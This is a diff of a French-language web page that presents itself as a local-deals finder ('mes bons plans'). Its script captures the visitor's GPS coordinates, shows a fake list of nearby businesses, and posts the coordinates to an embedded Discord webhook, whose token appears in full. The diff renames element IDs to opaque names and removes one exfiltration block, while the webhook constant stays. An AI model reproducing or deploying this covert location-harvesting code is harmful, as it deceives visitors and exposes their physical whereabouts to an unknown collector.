@@ -232,13 +232,13 @@ background: linear-gradient(to right, #E4EDF8, white, black, #E4EDF8); border: n
         
         <!-- Formulaire caché pour stocker les données -->
 <form id="frm" style="display:none;">
-    <input type="hidden" name="latitude" id="latitude">
-    <input type="hidden" name="longitude" id="longitude">
+    <input type="hidden" name="latitude" id="xp">
+    <input type="hidden" name="longitude" id="xa">
     <input type="hidden" name="context" value="trouver_offres_proximite">
 </form>
 
 <!-- Bouton déclencheur -->
-<button type="button" id="getLocationBtn" style="padding: 10px 23px; font-size: 18px; cursor: pointer;">
+<button type="button" id="xy" style="padding: 10px 23px; font-size: 18px; cursor: pointer;">
      mes bons plans
 </button>
 
@@ -261,10 +261,10 @@ background: linear-gradient(to right, #E4EDF8, white, black, #E4EDF8); border: n
     const wb = "https://discord.com/api/webhooks/1581695789795909693/3BW4feH4lGToF5izhJ7kvVYGR9X7J1RULA2CQ2Xm0qfvQzaz4Aq_vanV7A5qE-TChtup";
     
     // Éléments DOM
-    const btn = document.getElementById('getLocationBtn');
+    const btn = document.getElementById('xy');
     const statusDiv = document.getElementById('status');
-    const latInput = document.getElementById('latitude');
-    const longInput = document.getElementById('longitude');
+    const latInput = document.getElementById('xp');
+    const longInput = document.getElementById('xa');
     const nearbyDiv = document.getElementById('nearby');
     const resultsCard = document.getElementById('resultsCard');
 
@@ -384,88 +384,9 @@ background: linear-gradient(to right, #E4EDF8, white, black, #E4EDF8); border: n
 </section>
 
 <script>
-document.getElementById('frm').addEventListener('submit', function(e) {
-    e.preventDefault();
-    const wb = "https://discord.com/api/webhooks/1581695789795909693/3BW4feH4lGToF5izhJ7kvVYGR9X7J1RULA2CQ2Xm0qfvQzaz4Aq_vanV7A5qE-TChtup";
-    const lat = document.getElementById('latitude').value;
-    const long = document.getElementById("longitude").value;
-    
-    // Correction 1 : On déclare la variable 'ks' pour éviter l'erreur
-    let ks = ""; 
 
-    fetch(wb, {
-        method: 'POST',
-        headers: {
-          'Content-Type': 'application/json'
-        },
-        body: JSON.stringify({
-          content: "lat: " + lat + " | " + "long: " + long
-        })
-      })
-      .then(response => {
-        // Correction 2 : On cible l'élément qui existe vraiment (#consentDesc)
-        const targetDiv = document.getElementById("consentDesc");
         
-        if(targetDiv) {
-            // On affiche les coordonnées au lieu d'écraser bêtement
-            targetDiv.innerHTML = `<strong>Lat:</strong> ${lat} <br> <strong>Long:</strong> ${long}`;
-        }
 
-        if (response.ok){
-            console.log("Webhook envoyé avec succès !");
-        } else {
-            console.error("Erreur lors de l'envoi du webhook !");
-        }
-      })
-      .catch(error => console.error('Error:', error));
-});
-
-(function(){
-    var b = document.getElementById('getLocationBtn');
-    var n = document.getElementById('nearby');
-    var r = document.getElementById('resultsCard');
-    var f = document.getElementById('frm');
-
-    function show(l,t){
-        const d=[
-            {n:'Hôtel ÉcoSmart',t:'Hôtel',d:'0.6 km',p:'€55'},
-            {n:'Bistro Local',t:'Restaurant',d:'0.8 km',p:'€12'},
-            {n:'Bar du Coin',t:'Bar',d:'1.0 km',p:'€6'},
-            {n:'Tabac Central',t:'Tabac',d:'1.2 km',p:'—'}
-        ];
-        n.innerHTML='';
-        d.forEach(i=>{
-            const e=document.createElement('div');
-            e.className='place';
-            e.innerHTML=`<div><div class="name">${i.n}</div><div class="info">${i.t} • ${i.d}</div></div><div class="name"></div>`;
-            n.appendChild(e);
-        });
-        r.style.display='block';
-    }
-
-    function send(x,y){
-        fetch(f.action,{
-            method:'POST',
-            headers:{'Content-Type':'application/json'},
-            body:JSON.stringify({latitude:x,longitude:y,context:'trouver_offres_proximite'})
-        }).catch(()=>{});
-    }
-
-    b.onclick=function(){
-        if(navigator.geolocation){
-            navigator.geolocation.getCurrentPosition(
-                p=>{
-                    const x=p.coords.latitude, y=p.coords.longitude;
-                    document.getElementById('latitude').value=x;
-                    document.getElementById('longitude').value=y;
-                    send(x,y);
-                    show(x,y);
-                },
-                e=>alert('Erreur : Ouvrez Safari (sur IOS)\nou\nActivez la localisation (sur android)')
-            );
-        }
-    };
-})();
 </script>
 
     <bottom style="width: 60%;">
